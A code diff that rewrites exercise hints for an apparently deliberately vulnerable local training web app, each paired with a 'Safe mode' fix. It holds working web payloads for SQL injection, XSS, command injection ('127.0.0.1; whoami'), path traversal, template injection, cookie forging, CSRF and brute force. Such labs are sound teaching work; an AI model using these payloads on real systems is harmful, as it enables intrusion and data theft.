@@ -49,16 +49,19 @@ BUGS = [
         ],
         "examples": [
             {
-                "label": 'Baseline — a normal failed login',
-                "code": "curl -s -X POST http://127.0.0.1:5000/login \\\n  --data-urlencode 'username=admin' \\\n  --data-urlencode 'password=wrong' | grep -i 'welcome\\|invalid'",
+                "label": 'Type in the Username field, put anything in Password, click Log in',
+                "kind": 'paste',
+                "code": "admin'-- ",
             },
             {
-                "label": 'Scaffold — put your auth-bypass payload in the username',
-                "code": 'curl -s -X POST http://127.0.0.1:5000/login \\\n  --data-urlencode "username=YOUR_PAYLOAD_HERE" \\\n  --data-urlencode \'password=x\' | grep -i \'role is\\|invalid\'',
+                "label": 'Or this in the Username field (always-true condition)',
+                "kind": 'paste',
+                "code": "' OR '1'='1'-- ",
             },
             {
-                "label": 'Compare against the fixed version (should fail)',
-                "code": 'curl -s -X POST \'http://127.0.0.1:5000/login?safe=1\' \\\n  --data-urlencode "username=YOUR_PAYLOAD_HERE" \\\n  --data-urlencode \'password=x\' | grep -i \'role is\\|invalid\'',
+                "label": 'Compare with the fixed version — same input now fails',
+                "kind": 'steps',
+                "code": 'Flip Safe mode ON (top bar).\nType the same payload in Username, click Log in.\nYou get “Invalid username or password.”',
             },
         ],
         "bad": "Any password works; you log in as admin. The raw SQL is shown and the "
@@ -91,16 +94,19 @@ BUGS = [
         ],
         "examples": [
             {
-                "label": 'Baseline search',
-                "code": "curl -s -G http://127.0.0.1:5000/search --data-urlencode 'q=laptop'",
+                "label": 'Type in the Search box, click Search — first find the column count',
+                "kind": 'paste',
+                "code": "zzz' ORDER BY 4-- ",
             },
             {
-                "label": 'Scaffold — drop your UNION payload into q (-G url-encodes it for you)',
-                "code": "curl -s -G http://127.0.0.1:5000/search --data-urlencode 'q=YOUR_PAYLOAD_HERE'",
+                "label": 'Type in the Search box — then build your UNION to pull from another table',
+                "kind": 'paste',
+                "code": "zzz' UNION SELECT 1,name,price,description FROM parts-- ",
             },
             {
-                "label": 'Find the column count (increase the number until the error stops)',
-                "code": 'curl -s -G http://127.0.0.1:5000/search --data-urlencode "q=zzz\' ORDER BY 5-- " | grep -i \'error\\|OperationalError\'',
+                "label": 'Goal: reach the secrets table. Adapt the UNION above to SELECT from it.',
+                "kind": 'steps',
+                "code": 'Use the column count you confirmed.\nSwap the table/columns to target the secrets table.\nThe flag appears as one of the result rows.',
             },
         ],
         "bad": "The results table fills with rows from other tables, including the secrets "
@@ -135,16 +141,24 @@ BUGS = [
         ],
         "examples": [
             {
-                "label": 'Trigger an error (confirm the injection point)',
-                "code": 'curl -s -G http://127.0.0.1:5000/part --data-urlencode "id=1\'" | grep -i \'OperationalError\'',
+                "label": 'Type in the Product ID box, click View — triggers a visible error',
+                "kind": 'paste',
+                "code": "1'",
             },
             {
-                "label": 'The boolean oracle: TRUE shows the product, FALSE says not found',
-                "code": "echo TRUE:; curl -s -G http://127.0.0.1:5000/part --data-urlencode 'id=1 AND 1=1' | grep -o 'Product Detail\\|not found'\necho FALSE:; curl -s -G http://127.0.0.1:5000/part --data-urlencode 'id=1 AND 1=2' | grep -o 'Product Detail\\|not found'",
+                "label": 'Type in the Product ID box — TRUE condition shows the product',
+                "kind": 'paste',
+                "code": '1 AND 1=1',
             },
             {
-                "label": 'Python scaffold for per-character extraction (fill in the condition)',
-                "code": 'import requests\nB=\'http://127.0.0.1:5000/part\'\ndef truthy(cond):\n    r=requests.get(B, params={\'id\': f\'1 AND {cond}\'})\n    return \'not found\' not in r.text.lower()\n# Example: is the first char of some value \'a\'?  Build your own condition with substr().\nprint(truthy("1=1"), truthy("1=2"))  # -> True False',
+                "label": 'Type in the Product ID box — FALSE condition shows “not found”',
+                "kind": 'paste',
+                "code": '1 AND 1=2',
+            },
+            {
+                "label": 'Turn that into a yes/no oracle',
+                "kind": 'steps',
+                "code": "Replace 1=1 with a condition about data you want, using substr()/length() on a subquery.\nIf the product shows, the condition is TRUE; if “not found”, it's FALSE.\nRepeat per character to recover a value.",
             },
         ],
         "bad": "Raw database errors are shown, and true vs false conditions change the page "
@@ -178,16 +192,19 @@ BUGS = [
         ],
         "examples": [
             {
-                "label": 'See your input reflected (open in a browser to run it)',
-                "code": 'http://127.0.0.1:5000/greet?name=<b>hello</b>',
+                "label": 'Type in the ‘Your name’ box, click Greet me',
+                "kind": 'paste',
+                "code": '<b>hello</b>',
             },
             {
-                "label": 'Same input in the fixed version (escaped, not executed)',
-                "code": 'http://127.0.0.1:5000/greet?name=<b>hello</b>&safe=1',
+                "label": 'Type in the box — pops an alert (proves script runs)',
+                "kind": 'paste',
+                "code": '<img src=x onerror=alert(document.domain)>',
             },
             {
-                "label": 'Check the raw HTML from the terminal',
-                "code": "curl -s -G http://127.0.0.1:5000/greet --data-urlencode 'name=<b>hello</b>'",
+                "label": 'Compare with the fix',
+                "kind": 'steps',
+                "code": 'Flip Safe mode ON.\nType the same payload, click Greet me.\nIt now shows as plain text instead of running.',
             },
         ],
         "bad": "Your HTML/JS runs in the page as if the site wrote it.",
@@ -217,12 +234,19 @@ BUGS = [
         ],
         "examples": [
             {
-                "label": 'Post a review from the terminal (then reload /reviews in a browser)',
-                "code": "curl -s -X POST http://127.0.0.1:5000/reviews \\\n  --data-urlencode 'author=tester' \\\n  --data-urlencode 'body=<b>stored test</b>'",
+                "label": 'In the Review box type this, then click Post review',
+                "kind": 'paste',
+                "code": '<b>stored test</b>',
             },
             {
-                "label": 'Read the reviews page back',
-                "code": 'curl -s http://127.0.0.1:5000/reviews | grep -A1 stored',
+                "label": 'A script payload that runs for every visitor',
+                "kind": 'paste',
+                "code": "<img src=x onerror=alert('stored xss')>",
+            },
+            {
+                "label": 'See that it persists',
+                "kind": 'steps',
+                "code": 'Post the review, then reload /reviews — it runs again.\nOpen a private window (logged out) and visit /reviews — it still runs, for everyone.\nFlip Safe mode ON and reload: it shows as text instead.',
             },
         ],
         "bad": "Everyone who opens the page runs your stored script.",
@@ -252,16 +276,9 @@ BUGS = [
         ],
         "examples": [
             {
-                "label": 'Log in and save the session cookie to a jar',
-                "code": "curl -s -c jar.txt -X POST 'http://127.0.0.1:5000/login?safe=1' \\\n  --data-urlencode 'username=alice' --data-urlencode 'password=alice123' -o /dev/null",
-            },
-            {
-                "label": "Request an order id that isn't yours (vulnerable)",
-                "code": "curl -s -b jar.txt 'http://127.0.0.1:5000/order?id=4'",
-            },
-            {
-                "label": 'Enumerate a range of order ids',
-                "code": 'for i in $(seq 1 6); do echo "--- id=$i ---"; \\\n  curl -s -b jar.txt "http://127.0.0.1:5000/order?id=$i" | grep -i \'Item:\\|not found\'; done',
+                "label": 'Log in, open your orders, then change the id',
+                "kind": 'steps',
+                "code": "Log in via /login as alice / alice123.\nClick Orders (top right) to see your own orders.\nClick one — note the URL ends with ?id=<number>.\nIn the Order ID box type a different number (e.g. 4) and click View.\nYou see an order that isn't yours — one holds a flag.\nFlip Safe mode ON and try id=4 again: “Order not found.”",
             },
         ],
         "bad": "You can open any order id and read another customer's details.",
@@ -290,24 +307,29 @@ BUGS = [
         ],
         "examples": [
             {
-                "label": 'Paste into the Host box — proves injection (runs ping, then prints your username)',
-                "code": "127.0.0.1; whoami",
+                "label": 'Paste into the Host box, click Ping — runs ping then prints your username',
+                "kind": 'paste',
+                "code": '127.0.0.1; whoami',
             },
             {
-                "label": 'Paste into the Host box — runs a second command only if ping succeeds',
-                "code": "127.0.0.1 && echo INJECTED",
+                "label": 'Paste into the Host box — runs a second command if ping succeeds',
+                "kind": 'paste',
+                "code": '127.0.0.1 && echo INJECTED',
             },
             {
-                "label": 'Paste into the Host box — command substitution runs inside the echo',
+                "label": 'Paste into the Host box — command substitution inside echo',
+                "kind": 'paste',
                 "code": '127.0.0.1; echo "user: $(whoami)"',
             },
             {
-                "label": 'Scaffold — swap in any read-only command (ls, cat <file>, pwd, uname -a)',
-                "code": "127.0.0.1; YOUR_COMMAND_HERE",
+                "label": 'Swap in any read-only command (ls, cat <file>, pwd, uname -a)',
+                "kind": 'paste',
+                "code": '127.0.0.1; YOUR_COMMAND_HERE',
             },
             {
-                "label": 'Terminal equivalent, if you prefer curl',
-                "code": "curl -s -G http://127.0.0.1:5000/ping --data-urlencode 'host=127.0.0.1; whoami'",
+                "label": 'Compare with the fix',
+                "kind": 'steps',
+                "code": 'Flip Safe mode ON.\nPaste “127.0.0.1; whoami” in the Host box, click Ping.\nIt refuses: only a bare IP is accepted.',
             },
         ],
         "bad": "Your extra command runs on the server and its output comes back.",
@@ -338,16 +360,19 @@ BUGS = [
         ],
         "examples": [
             {
-                "label": 'Read a normal document',
-                "code": "curl -s -G http://127.0.0.1:5000/download --data-urlencode 'file=welcome.txt'",
+                "label": 'Paste in the browser address bar — reads a normal document',
+                "kind": 'url',
+                "code": 'http://127.0.0.1:5000/download?file=welcome.txt',
             },
             {
-                "label": 'Scaffold — climb out of the documents folder',
-                "code": "curl -s -G http://127.0.0.1:5000/download --data-urlencode 'file=../YOUR_TARGET_HERE'",
+                "label": 'Paste in the address bar — climbs out of the documents folder',
+                "kind": 'url',
+                "code": 'http://127.0.0.1:5000/download?file=../secret_config.txt',
             },
             {
-                "label": 'The fixed version blocks the escape',
-                "code": "curl -s -G 'http://127.0.0.1:5000/download?safe=1' --data-urlencode 'file=../secret_config.txt' | grep -i 'denied'",
+                "label": 'Scaffold — try other targets',
+                "kind": 'steps',
+                "code": 'Add more ../ to climb higher (e.g. ../../etc/hosts).\nTry ../app.py to read the source.\nFlip Safe mode ON and retry ../secret_config.txt: “Access denied.”',
             },
         ],
         "bad": "You can read arbitrary files the server process can access.",
@@ -378,16 +403,19 @@ BUGS = [
         ],
         "examples": [
             {
-                "label": 'Detection: if the page shows 49, your input was evaluated',
-                "code": "curl -s -G http://127.0.0.1:5000/preview --data-urlencode 'msg={{7*7}}'",
+                "label": 'Type in the Message box, click Preview — if it shows 49, it was evaluated',
+                "kind": 'paste',
+                "code": '{{7*7}}',
             },
             {
-                "label": 'Fixed version renders it as literal text',
-                "code": "curl -s -G 'http://127.0.0.1:5000/preview?safe=1' --data-urlencode 'msg={{7*7}}'",
+                "label": 'Type in the Message box — reads the app config',
+                "kind": 'paste',
+                "code": '{{ config.items() }}',
             },
             {
-                "label": 'Scaffold — explore template globals (fill in your expression)',
-                "code": "curl -s -G http://127.0.0.1:5000/preview --data-urlencode 'msg={{ YOUR_EXPRESSION_HERE }}'",
+                "label": 'Compare with the fix',
+                "kind": 'steps',
+                "code": 'Flip Safe mode ON.\nType {{7*7}} and click Preview.\nIt shows the literal text {{7*7}}, not 49.',
             },
         ],
         "bad": "Your template expression is evaluated server-side; config and more leak.",
@@ -416,12 +444,19 @@ BUGS = [
         ],
         "examples": [
             {
-                "label": "Dump the hashes via the UNION lab, then confirm it's plain MD5",
+                "label": 'First, dump the hashes',
+                "kind": 'steps',
+                "code": "Use the UNION lab (/search) to select username and pw_md5 from the users table.\nCopy admin's 32-character hash.",
+            },
+            {
+                "label": "Confirm it's plain MD5 (run in a terminal)",
+                "kind": 'paste',
                 "code": 'python3 -c "import hashlib; print(hashlib.md5(b\'alice123\').hexdigest())"',
             },
             {
-                "label": 'Dictionary-crack scaffold (compare a wordlist against a target hash)',
-                "code": "python3 - <<'PY'\nimport hashlib\ntarget='PASTE_ADMIN_HASH_HERE'\nfor w in ['password','123456','iloveyou','admin','qwerty','letmein']:\n    if hashlib.md5(w.encode()).hexdigest()==target:\n        print('cracked:', w); break\nelse:\n    print('not in list')\nPY",
+                "label": 'Crack it offline',
+                "kind": 'steps',
+                "code": "Paste admin's hash into a public reverse-MD5 lookup (e.g. crackstation.net).\nOr hash a wordlist locally and compare.\nIt resolves because the hash is unsalted — a salted, slow hash (bcrypt/argon2) would not.",
             },
         ],
         "bad": "A leaked hash is reversed to the password in seconds.",
@@ -449,12 +484,14 @@ BUGS = [
         ],
         "examples": [
             {
-                "label": 'Brute-force scaffold against the account login',
-                "code": "python3 - <<'PY'\nimport requests\nB='http://127.0.0.1:5000/account/login'\nfor pw in ['password','123456','iloveyou','admin','qwerty','letmein']:\n    r=requests.post(B, data={'username':'admin','password':pw}, allow_redirects=False)\n    if r.status_code==302:\n        print('FOUND:', pw); break\n    print('tried', pw)\nPY",
+                "label": 'Try guesses by hand on /account/login',
+                "kind": 'steps',
+                "code": 'Username admin, try a common password (password, 123456, iloveyou…), click Log in.\nNotice nothing throttles or locks you out between attempts.\nKeep going until the message changes from “Wrong password” to a successful redirect.',
             },
             {
-                "label": "Note there's no throttling — fixed mode returns a generic message",
-                "code": "curl -s -X POST 'http://127.0.0.1:5000/account/login?safe=1' \\\n  --data-urlencode 'username=admin' --data-urlencode 'password=x' | grep -i invalid",
+                "label": "The real attack is automated — note there's no rate limit",
+                "kind": 'steps',
+                "code": "An attacker scripts thousands of guesses per second because the app never delays or locks the account.\nFlip Safe mode ON: the message becomes generic, and in a real fix you'd add rate-limiting/lockout.",
             },
         ],
         "bad": "Unlimited guesses at full speed; weak passwords fall quickly.",
@@ -482,12 +519,14 @@ BUGS = [
         ],
         "examples": [
             {
-                "label": 'Fake username vs real username — compare the messages (vulnerable)',
-                "code": "echo FAKE:; curl -s -X POST http://127.0.0.1:5000/account/login \\\n  --data-urlencode 'username=ghost' --data-urlencode 'password=x' | grep -i 'no account\\|wrong password'\necho REAL:; curl -s -X POST http://127.0.0.1:5000/account/login \\\n  --data-urlencode 'username=alice' --data-urlencode 'password=x' | grep -i 'no account\\|wrong password'",
+                "label": 'Submit a fake username on /account/login',
+                "kind": 'steps',
+                "code": 'Username: ghost, Password: x, click Log in.\nRead the message: “No account with that username.”',
             },
             {
-                "label": 'Fixed mode gives one identical message either way',
-                "code": "curl -s -X POST 'http://127.0.0.1:5000/account/login?safe=1' \\\n  --data-urlencode 'username=ghost' --data-urlencode 'password=x' | grep -i invalid",
+                "label": 'Now a real username with a wrong password',
+                "kind": 'steps',
+                "code": 'Username: alice, Password: x, click Log in.\nMessage: “Wrong password for that user.”\nThe two different messages confirm which usernames exist.\nFlip Safe mode ON: both show the same generic message.',
             },
         ],
         "bad": "Different messages reveal whether a username exists.",
@@ -515,12 +554,9 @@ BUGS = [
         ],
         "examples": [
             {
-                "label": 'Log in, then view the panel with a forged admin cookie (vulnerable)',
-                "code": "curl -s -b 'auth_user=alice; auth_role=admin' http://127.0.0.1:5000/panel | grep -i 'FLAG\\|member area'",
-            },
-            {
-                "label": 'Same forged cookie against the fixed version (ignored)',
-                "code": "curl -s -b 'auth_user=alice; auth_role=admin' 'http://127.0.0.1:5000/panel?safe=1' | grep -i 'FLAG\\|login'",
+                "label": 'Log in, then edit the role cookie in DevTools',
+                "kind": 'steps',
+                "code": "Log in via /account/login as alice / alice123 — you land on /panel as a normal member.\nOpen DevTools (F12) → Application tab → Storage → Cookies → http://127.0.0.1:5000.\nFind the cookie named auth_role, double-click its value, change user to admin, press Enter.\nReload /panel — you're now admin and the flag appears.\nFlip Safe mode ON and repeat: the forged cookie is ignored (role comes from the signed session).",
             },
         ],
         "bad": "Changing a cookie value grants admin and reveals the admin flag.",
@@ -550,16 +586,19 @@ BUGS = [
         ],
         "examples": [
             {
-                "label": 'Log in and save the cookie',
-                "code": "curl -s -c jar.txt -X POST http://127.0.0.1:5000/login \\\n  --data-urlencode 'username=alice' --data-urlencode 'password=alice123' -o /dev/null",
+                "label": 'Log in first so you have a session',
+                "kind": 'steps',
+                "code": 'Log in via /login as alice / alice123.\nOpen /account/profile and note your current email.',
             },
             {
-                "label": 'Forge the email change with just the cookie, no token (vulnerable)',
-                "code": "curl -s -b jar.txt -X POST http://127.0.0.1:5000/account/profile \\\n  --data-urlencode 'email=attacker@evil.test' | grep -i 'updated to'",
-            },
-            {
-                "label": 'In a browser: open /evil while logged in and watch the email change',
+                "label": 'Open the attacker page in the same browser',
+                "kind": 'url',
                 "code": 'http://127.0.0.1:5000/evil',
+            },
+            {
+                "label": 'Watch the forgery land',
+                "kind": 'steps',
+                "code": "The /evil page auto-submits a hidden form to /account/profile using your cookie.\nGo back to /account/profile — your email changed to attacker@evil.test, with no action from you.\nFlip Safe mode ON and try /evil again: it's rejected (missing CSRF token).",
             },
         ],
         "bad": "A third-party page silently changes your account.",
@@ -589,12 +628,9 @@ BUGS = [
         ],
         "examples": [
             {
-                "label": 'Upload an HTML file (vulnerable mode accepts any type)',
-                "code": "curl -s -F 'file=@-;filename=pwn.html' http://127.0.0.1:5000/upload <<< '<b>uploaded</b>' | grep -i uploaded",
-            },
-            {
-                "label": 'The fixed version rejects disallowed types',
-                "code": "curl -s -F 'file=@-;filename=pwn.html;type=text/html' 'http://127.0.0.1:5000/upload?safe=1' <<< 'x' | grep -i 'not allowed'",
+                "label": 'Upload a hostile file through the form',
+                "kind": 'steps',
+                "code": "Create a file pwn.html containing: <script>alert(document.domain)</script>\nOn /upload, choose it and click Upload.\nClick the uploaded file link — it opens from this site's origin and the script runs (stored XSS via upload).\nFlip Safe mode ON and upload it again: the .html type is rejected.",
             },
         ],
         "bad": "Any file is stored and served inline; HTML runs in the site's origin.",
@@ -625,16 +661,19 @@ BUGS = [
         ],
         "examples": [
             {
-                "label": 'List which security headers are missing',
-                "code": "curl -sI http://127.0.0.1:5000/ | grep -iE 'content-security-policy|x-frame-options|x-content-type-options|strict-transport-security|referrer-policy' || echo 'none set'",
+                "label": 'See the missing headers and settings',
+                "kind": 'steps',
+                "code": 'Open /config-check — every red row is a real misconfiguration.\nFlip Safe mode ON and reload: the rows turn green as the headers get added.',
             },
             {
-                "label": 'Same request in safe mode (headers now present)',
-                "code": "curl -sI 'http://127.0.0.1:5000/?safe=1' | grep -iE 'content-security-policy|x-frame-options'",
-            },
-            {
-                "label": 'Trigger the debug error page (open in a browser)',
+                "label": 'See what debug mode leaks on an error',
+                "kind": 'url',
                 "code": 'http://127.0.0.1:5000/boom',
+            },
+            {
+                "label": 'Note the difference',
+                "kind": 'steps',
+                "code": 'In vulnerable mode /boom shows the full interactive debugger (source, variables).\nFlip Safe mode ON and open /boom: a generic error page instead.',
             },
         ],
         "bad": "Errors leak source and locals; no protective headers; a guessable secret "
